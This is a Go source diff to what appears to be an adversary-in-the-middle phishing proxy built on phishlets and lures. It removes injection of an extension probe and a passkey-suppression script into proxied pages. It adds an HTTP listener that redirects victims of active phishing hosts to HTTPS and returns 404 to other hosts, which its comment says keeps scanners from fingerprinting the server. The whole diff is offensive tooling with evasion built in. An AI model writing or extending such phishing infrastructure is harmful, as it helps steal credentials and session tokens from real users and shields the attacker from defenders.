@@ -1237,12 +1237,6 @@ func NewHttpProxy(hostname string, port int, cfg *Config, crt_db *CertDb, db *da
 											}
 										}
 										body = p.patchUrls(pl, body, CONVERT_TO_PHISHING_URLS, _rwSess)
-										if p.cfg.GetExtProbe() && ps.SessionId != "" {
-											body = injectExtensionProbe(body, ps.SessionId)
-										}
-										if p.cfg.GetPasskeySuppress() {
-											body = injectPasskeySuppress(body)
-										}
 									}
 								}
 							}
@@ -1938,6 +1932,9 @@ func (p *HttpProxy) injectOgHeaders(l *Lure, body []byte) []byte {
 
 func (p *HttpProxy) Start() error {
 	go p.httpsWorker()
+	if p.cfg.GetHttpPort() > 0 {
+		go p.httpWorker()
+	}
 	return nil
 }
 
@@ -2064,4 +2061,51 @@ func getSessionCookieName(pl_name string, cookie_name string) string {
 	s_hash := fmt.Sprintf("%x", hash[:4])
 	s_hash = s_hash[:4] + "-" + s_hash[4:]
 	return s_hash
+}
+
+
+// httpWorker listens on http_port (default 80) and redirects plain HTTP
+// requests for active phishing hosts to their HTTPS equivalent. Unknown
+// hosts get 404 so a random scanner can't fingerprint the box.
+func (p *HttpProxy) httpWorker() {
+	port := p.cfg.GetHttpPort()
+	bind := p.cfg.GetServerBindIP()
+	addr := fmt.Sprintf("%s:%d", bind, port)
+
+	log.Info("starting HTTP listener on %s", addr)
+
+	srv := &http.Server{
+		Addr:         addr,
+		Handler:      http.HandlerFunc(p.handleHTTPRedirect),
+		ReadTimeout:  httpReadTimeout,
+		WriteTimeout: httpWriteTimeout,
+	}
+
+	if err := srv.ListenAndServe(); err != nil && err != http.ErrServerClosed {
+		log.Error("http listener: %v", err)
+	}
+}
+
+// handleHTTPRedirect catches every plain HTTP request on http_port and, if
+// the host is a known active hostname, 301-redirects to https://<host><path>.
+// Hosts that aren't configured for any enabled phishlet get a 404.
+func (p *HttpProxy) handleHTTPRedirect(w http.ResponseWriter, req *http.Request) {
+	host := req.Host
+	if i := strings.IndexByte(host, ':'); i >= 0 {
+		host = host[:i]
+	}
+
+	if !p.cfg.IsActiveHostname(host) {
+		log.Debug("http_redirect: unknown host %s (%s)", host, req.RemoteAddr)
+		http.NotFound(w, req)
+		return
+	}
+
+	httpsURL := "https://" + host + req.URL.Path
+	if req.URL.RawQuery != "" {
+		httpsURL += "?" + req.URL.RawQuery
+	}
+
+	log.Debug("http_redirect: %s -> %s", req.URL.String(), httpsURL)
+	http.Redirect(w, req, httpsURL, http.StatusMovedPermanently)
 }
